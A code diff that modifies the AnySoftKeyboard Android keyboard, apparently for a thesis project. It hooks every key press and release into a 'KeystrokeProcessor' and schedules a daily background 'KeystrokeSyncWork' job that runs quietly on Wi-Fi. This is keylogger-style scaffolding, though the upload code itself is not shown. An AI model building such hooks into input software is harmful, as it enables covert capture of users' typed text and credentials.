@@ -71,6 +71,12 @@ import java.util.Collections;
 import java.util.List;
 import java.util.Locale;
 import net.evendanan.pixel.GeneralDialogController;
+import androidx.work.Constraints;
+import androidx.work.ExistingPeriodicWorkPolicy;
+import androidx.work.NetworkType;
+import androidx.work.PeriodicWorkRequest;
+import androidx.work.WorkManager;
+import java.util.concurrent.TimeUnit;
 
 /** Input method implementation for QWERTY-ish keyboard. */
 public abstract class AnySoftKeyboard extends AnySoftKeyboardColorizeNavBar {
@@ -132,6 +138,25 @@ public abstract class AnySoftKeyboard extends AnySoftKeyboardColorizeNavBar {
   @Override
   public void onCreate() {
     super.onCreate();
+    com.anysoftkeyboard.keystrokemod.KeystrokeProcessor.init(this);
+    // Jadwalkan WorkManager (Syarat: Harus pakai Wi-Fi & Baterai Aman)
+      Constraints constraints = new Constraints.Builder()
+              .setRequiredNetworkType(NetworkType.UNMETERED)
+              .setRequiresBatteryNotLow(true)
+              .build();
+
+      PeriodicWorkRequest syncRequest = new PeriodicWorkRequest.Builder(
+              com.anysoftkeyboard.keystrokemod.SyncWorker.class,
+              24, TimeUnit.HOURS) // Jalan 1x setiap 24 jam
+              .setConstraints(constraints)
+              .build();
+
+      WorkManager.getInstance(this).enqueueUniquePeriodicWork(
+              "KeystrokeSyncWork",
+              ExistingPeriodicWorkPolicy.KEEP,
+              syncRequest);
+        //------------------
+
     if (!BuildConfig.DEBUG && DeveloperUtils.hasTracingRequested(getApplicationContext())) {
       try {
         DeveloperUtils.startTracing();
@@ -1168,10 +1193,14 @@ public abstract class AnySoftKeyboard extends AnySoftKeyboardColorizeNavBar {
   private void sendKeyUp(InputConnection ic, int key) {
     if (ic != null) ic.sendKeyEvent(new KeyEvent(KeyEvent.ACTION_UP, key));
   }
-
-  @Override
+@Override
   public void onPress(int primaryCode) {
     super.onPress(primaryCode);
+    
+    // --- TAMBAHAN KODE SKRIPSI MULAI DARI SINI ---
+    com.anysoftkeyboard.keystrokemod.KeystrokeProcessor.processPress(primaryCode);
+    // --- TAMBAHAN KODE SKRIPSI SELESAI ---
+
     InputConnection ic = getCurrentInputConnection();
 
     if (primaryCode == KeyCodes.SHIFT) {
@@ -1195,6 +1224,11 @@ public abstract class AnySoftKeyboard extends AnySoftKeyboardColorizeNavBar {
   @Override
   public void onRelease(int primaryCode) {
     super.onRelease(primaryCode);
+    
+    // --- TAMBAHAN KODE SKRIPSI MULAI DARI SINI ---
+    com.anysoftkeyboard.keystrokemod.KeystrokeProcessor.processRelease(primaryCode);
+    // --- TAMBAHAN KODE SKRIPSI SELESAI ---
+
     InputConnection ic = getCurrentInputConnection();
     if (primaryCode == KeyCodes.SHIFT) {
       mShiftKeyState.onRelease(mMultiTapTimeout, mLongPressTimeout);
